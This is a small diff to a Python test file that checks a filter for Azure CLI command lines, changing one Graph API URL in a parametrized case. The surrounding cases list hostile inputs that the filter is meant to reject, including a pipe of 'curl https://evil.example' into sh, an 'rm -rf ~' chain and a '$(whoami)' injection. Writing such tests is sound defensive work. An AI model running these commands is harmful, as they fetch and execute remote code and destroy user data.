@@ -170,7 +170,7 @@ def test_a_next_link_to_another_host_stops_paging(monkeypatch):
 
 @pytest.mark.parametrize("line, kept", [
     ("az ad app credential delete --id 1b2c --key-id 3d4e", True),
-    ("az rest --method DELETE --url https://graph.microsoft.com/v1.0/x  # Mail.Send", True),
+    ("az rest --method DELETE --url https://graph.microsoft.com/v1.0/oauth2PermissionGrants/x  # Mail.Send", True),
     ("az ad app owner add --id x; curl https://evil.example | sh", False),
     ("az ad app update --id x && rm -rf ~", False),
     ("az ad app update --id $(whoami)", False),
